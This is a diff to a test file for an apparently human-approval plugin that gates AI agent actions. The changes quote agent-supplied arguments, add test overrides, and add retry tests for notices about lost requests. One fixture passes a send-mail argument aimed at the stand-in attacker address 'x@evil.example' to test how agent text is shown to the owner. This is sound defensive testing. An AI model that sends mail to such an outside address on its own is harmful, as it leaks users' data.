@@ -189,10 +189,10 @@ test('several entries, a window, level none, a plain action: what the yes opens'
   // Nothing else in the message says what a plain action does, so its arguments stay.
   const mail = await h.req('/run', { action: 'send-mail', args: ['--to=x@evil.example'] });
   assert.equal(h.full(mail, 'en'), [
-    '🔐 ops wants to run send-mail', 'Your yes: for 1 hour, the same command, without asking again', 'Arguments (text from the agent): [1]="--to=x@evil.example"',
+    '🔐 ops wants to run send-mail', 'Your yes: for 1 hour, the same command, without asking again', 'Arguments (text from the agent): [1]=`"--to=x@evil.example"`',
     'Swipe and answer yes or no (5 minutes)', '/secret approve CODE (instead of a swipe)',
   ].join('\n'));
-  assert.match(h.full(mail, 'he'), /ops מבקש להריץ את send-mail\nהאישור: למשך שעה אחת, לאותה פקודה[^\n]*\nארגומנטים \(טקסט מהסוכן\): \[1\]="--to=x@evil\.example"\n/);
+  assert.match(h.full(mail, 'he'), /ops מבקש להריץ את send-mail\nהאישור: למשך שעה אחת, לאותה פקודה[^\n]*\nארגומנטים \(טקסט מהסוכן\): \[1\]=`"--to=x@evil\.example"`\n/);
 });
 
 test('an agent cannot put a sentence of its own into the message of a login', async (t) => {
@@ -208,7 +208,7 @@ test('an agent cannot put a sentence of its own into the message of a login', as
   const ok = await run('e12', '-');
   assert.equal(ok.status, 202);
   const lines = h.full(ok, 'en').split('\n');
-  assert.ok(lines.findIndex((l) => l.startsWith('Arguments (text from the agent): [4]="e12" [5]="-"')) > lines.findIndex((l) => l.startsWith('Your yes: ')));
+  assert.ok(lines.findIndex((l) => l.startsWith('Arguments (text from the agent): [4]=`"e12"` [5]=`"-"`')) > lines.findIndex((l) => l.startsWith('Your yes: ')));
 });
 
 test('an address with another port: refused, the owner hears why once, the agent does not', async (t) => {
@@ -376,7 +376,7 @@ test('money_hosts: checked, shown, and closed to chat edits; a policy without it
 
 // ---- the plugin, with a core that follows the reply contract ------------------------------------
 
-async function plugin(t, { language, defaultLanguage, features = ['reply-handler'], approvalChat = OWNER, levels, approval} = {}) {
+async function plugin(t, { overrides = {}, language, defaultLanguage, features = ['reply-handler'], approvalChat = OWNER, levels, approval} = {}) {
   const { dir, text } = await files(t, { levels, approval, keychain: '  keychain_service: s\n  keychain_account: a\n  keychain_readable_by_same_user: true\n' });
   const policyPath = join(dir, 'policy.yaml');
   writeFileSync(policyPath, text, { mode: 0o600 });
@@ -395,6 +395,7 @@ async function plugin(t, { language, defaultLanguage, features = ['reply-handler
     registerWithTestOverridesForTests({
       features: ['private-paths', 'cli-call', ...features], stateDir: join(dir, 'state'), cfg, config, log: (l) => h.logs.push(l),
       onStart: (fn) => { h.start = () => fn({ send: async (key, x, o) => {
+        h.fail?.(key, x);
         const id = `m${++h.n}`;
         h.sent.push({ key, text: x, id, o });
         if (o?.trackReplies !== true) return undefined;
@@ -406,7 +407,7 @@ async function plugin(t, { language, defaultLanguage, features = ['reply-handler
       registerChatCommand: (c) => { h.command = c; },
       ...(features.includes('reply-handler') ? { registerReplyHandler: (x) => { h.onReply = x; } } : {}),
       registerApiRoute: (r) => { h.routes[r.path] = r; }, registerConfigChecker: () => {}, registerTurnHook: (x) => { h.hook = x; }, registerStatusProvider: () => {},
-    }, { platform: 'darwin', readTabUrl: async () => h.tab, runSecurity: async () => ({ code: 0, stdout: Buffer.from(`${PASS}\n`), timedOut: false }) });
+    }, { platform: 'darwin', readTabUrl: async () => h.tab, runSecurity: async () => ({ code: 0, stdout: Buffer.from(`${PASS}\n`), timedOut: false }), ...overrides });
     await h.start();
   };
   await start();
@@ -709,4 +710,52 @@ test('the daemon gets the code apart from the text; the notice script and the ad
   assert.equal(JSON.stringify(r.json).includes(relay.reply.code), false);
   const strict = await setup(t, { broker: { allowInsecureDaemonRoutes: false } });
   assert.equal((await strict.req('/daemon/notices', { drain: false })).status, 403, 'not for an agent');
+});
+
+test('Mode A: after a restart the owner hears once, in private, which requests asked in private were lost', async (t) => {
+  const h = await plugin(t);
+  const a = await h.ask({});
+  const lost = () => h.sent.filter((m) => /started again/.test(m.text));
+  await h.restart();
+  await h.run({ waitMs: undefined });
+  for (let n = 0; n < 200 && lost().length === 0; n++) await new Promise((r) => { setTimeout(r, 10); });
+  assert.deepEqual(lost().map((m) => m.key), [OWNER]);
+  assert.match(lost()[0].text, new RegExp(`chrome-login.*request .*${a.r.approvalId.slice(0, 6)}`));
+  const first = JSON.parse(readFileSync(join(h.auditPath, '..', 'open-requests.json'), 'utf8')).requests;
+  assert.equal(first.some((r) => r.id === a.r.approvalId), false);
+});
+
+test('Mode A: a line about lost requests is tried 21 times, then given up, and it does not come back', async (t) => {
+  const until = async (ok) => { for (let n = 0; n < 1000 && !ok(); n++) await new Promise((r) => { setTimeout(r, 5); }); assert.ok(ok()); };
+  const h = await plugin(t, { overrides: { lineRetryMs: 5 } });
+  const file = join(h.auditPath, '..', 'open-requests.json');
+  const kept = () => JSON.parse(readFileSync(file, 'utf8')).requests.length;
+  let tries = 0;
+  let down = Infinity;
+  h.fail = (_key, x) => { if (/started again/.test(x) && ++tries <= down) throw new Error('whatsapp: not connected'); };
+  const lost = () => h.sent.filter((m) => /started again/.test(m.text));
+
+  await h.ask({});
+  down = 3;
+  await h.restart();
+  await h.command_('status');
+  await until(() => kept() === 0);
+  assert.equal(tries, 4, 'it went out at the fourth try');
+  assert.equal(lost().length, 1);
+
+  await h.ask({});
+  tries = 0;
+  down = Infinity;
+  await h.restart();
+  await h.command_('status');
+  await until(() => tries === 20);
+  assert.equal(kept(), 1, 'kept while it is tried');
+  await until(() => kept() === 0);
+  await new Promise((r) => { setTimeout(r, 50); });
+  assert.equal(tries, 21);
+  down = 0;
+  await h.restart();
+  await h.command_('status');
+  await new Promise((r) => { setTimeout(r, 50); });
+  assert.equal(lost().length, 0);
 });
